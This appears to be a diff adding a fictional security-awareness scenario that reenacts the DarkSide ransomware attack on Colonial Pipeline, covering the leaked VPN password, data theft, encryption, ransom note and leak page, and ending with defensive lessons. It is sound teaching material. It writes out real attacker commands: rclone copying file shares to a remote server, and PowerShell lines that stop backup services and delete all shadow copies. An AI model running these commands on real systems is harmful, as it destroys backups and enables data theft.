@@ -1,0 +1,144 @@
+# DarkSide (Colonial Pipeline, May 2021). Human-operated ransomware: the attackers came in with a leaked VPN password.
+os windows
+about
+  | DarkSide did not arrive in an email. Attackers signed in to the company's remote access with one old password that had leaked, with no second check.
+  | They copied the data out first, deleted the backups, then locked the files and threatened to publish what they took. Colonial Pipeline shut down its fuel pipeline while it recovered.
+
+# Step 1: what a defender would see in the remote-access log. The real victims saw nothing at the time.
+view darkside-vpn panel
+  title Remote access: sign-in log
+  app Company VPN
+  publisher Northwind IT
+  size 560x420
+  heading Recent sign-ins
+  icon shield-bad
+  | This log is what a defender can see. Nobody at the desk saw a warning when it happened.
+  bar One account signed in with a password only -> Review account -> notify:review
+  section Sign-in details
+  tone bad
+  row Account = svc-legacy (not used for 2 years)
+  row Signed in from = 203.0.113.77
+  row Time = 02:14, when nobody is working
+  row Second check (two-factor) = Not required
+  row Password found in a public leak = Yes
+  columns Account | From | Second check
+  cells dana.okafor | 192.0.2.40 | Phone prompt
+  cells marcus.lee | 192.0.2.41 | Phone prompt
+  cells svc-legacy | 203.0.113.77 | none
+  note One forgotten account without a second check was the whole way in.
+
+# Step 2: the copy tool. It is a free, ordinary file-copying program with no window and no signature.
+program rclone rclone
+  publisher none
+  signed no
+  description File copy tool
+  process rclone.exe
+  cpu 37
+  mem 120
+  parent cmd.exe
+  command C:\ProgramData\rclone.exe copy D:\Shares remote:upload
+  net 203.0.113.30:443 (upload)
+
+# Step 3: a PowerShell window that the real attack kept hidden. It is shown here as an illustration.
+view darkside-prep console
+  title Windows PowerShell (hidden in the real attack)
+  app Windows PowerShell
+  line PS C:\> Get-Service | Where-Object Name -match "sql|backup|veeam" | Stop-Service -Force
+  line Stopping service: SQL Server (MSSQLSERVER) ... done
+  line Stopping service: Backup Agent ... done
+  line PS C:\> Get-WmiObject Win32_ShadowCopy | ForEach-Object { $_.Delete() }
+  line Deleted shadow copy 1 of 4 ... 4 of 4
+  line PS C:\> # restore points and backups are gone
+  line (Illustration for training: nothing was run.)
+
+# The encryptor: a random file name, pushed to many computers at once by the attackers. No prompt, no window.
+program darkside-enc a8f3c1d2
+  publisher none
+  signed no
+  description Unknown program
+  process a8f3c1d2.exe
+  cpu 100
+  mem 210
+  parent services.exe
+  command C:\Windows\Temp\a8f3c1d2.exe -path C:\Users\dana
+
+step A password that should have been retired
+  look the Remote access log: one sign-in at 02:14 with no second check
+  | The attackers sign in through the company's remote access with an old account whose password had leaked. There is no malware yet, only a valid password.
+  | A second check, such as a code on a phone, would have stopped them.
+show darkside-vpn
+
+step They copy the data out first
+  look Task Manager: rclone.exe, using the network and the processor
+  | They use an ordinary, free file-copying tool to send the company's data to their own server. About 100 GB left in two hours.
+  | This is why they can threaten to publish it: even good backups cannot take stolen data back.
+attack data-exfil
+  | company documents
+  | staff records
+  | everything, before the lock
+launch rclone
+open taskmanager
+
+step Backups first, then the lock
+  look Documents: every file ends in .7e8f2a1c, and a padlock icon
+  | Before locking anything, they stop the backup and database services and delete the backups. Then the encryptor runs on many computers at once.
+  | Every file gets a new ending, the same eight characters for this victim. Opening one only says it cannot be opened.
+show darkside-prep
+launch darkside-enc
+attack ransomware-encrypt
+  | Q3-report.docx
+  | budget.xlsx
+  | notes.txt
+  | todo.txt
+encrypt Documents .7e8f2a1c
+encrypt Pictures .7e8f2a1c
+encrypt Desktop .7e8f2a1c
+open Documents
+open Documents/Q3-report.docx.7e8f2a1c
+
+step The note and the wallpaper
+  look the wallpaper and README.7e8f2a1c.TXT, which is in every folder
+  | A note called README is saved in every folder it locked, and the wallpaper changes. The note says the data is stolen and will be published if the company does not pay.
+  | The ransom was paid in bitcoin (about 75 coins). Part of it was later recovered by the FBI.
+file Desktop/README.7e8f2a1c.TXT
+  | Welcome to DarkSide.
+  |
+  | Your computers and servers are encrypted, backups are deleted, and we downloaded your private data.
+  | If you do not pay, the data will be published on our leak site.
+  | To get the decryptor, open the private page on the link below (a made-up address) with your personal key.
+  |
+  | http://darkside-payments.invalid  Key: 7e8f2a1c (training copy)
+  |
+  | (Fictional training copy. Nothing on this desktop is real.)
+file Documents/README.7e8f2a1c.TXT
+  | Welcome to DarkSide. Your computers and servers are encrypted, and we downloaded your private data.
+  | (Fictional training copy. Nothing on this desktop is real.)
+file Pictures/README.7e8f2a1c.TXT
+  | Welcome to DarkSide. Your computers and servers are encrypted, and we downloaded your private data.
+  | (Fictional training copy. Nothing on this desktop is real.)
+wallpaper #101010
+  | All of your files are encrypted!
+  | Find README.7e8f2a1c.TXT and follow the instructions.
+  | (Training illustration)
+open Desktop/README.7e8f2a1c.TXT
+
+step The threat to publish
+  look the leak page: a company card and a countdown
+  | If a company does not pay, the attackers publish its name and files on a leak page. This is why restoring from backup is not enough.
+page darkside-leak darkside-leaks.invalid
+  title Leak site (training copy)
+  brand DarkSide (illustration)
+  heading Companies that did not pay
+  | A made-up leak page. No real company or data is shown.
+  section Northwind (fictional)
+  tone bad
+  row Data copied = 100 GB
+  row Content = company documents, staff records
+  timer Files will be published in = 172800
+  note Training copy: no payment or publishing happens.
+  button Pay -> none
+open darkside-leak
+
+lesson
+  | Remove accounts that are no longer used, and protect every remote-access account with a second check such as a phone prompt.
+  | Keep offline backups the attackers cannot reach, and report an unexpected sign-in alert at once: it can be the first and last warning.
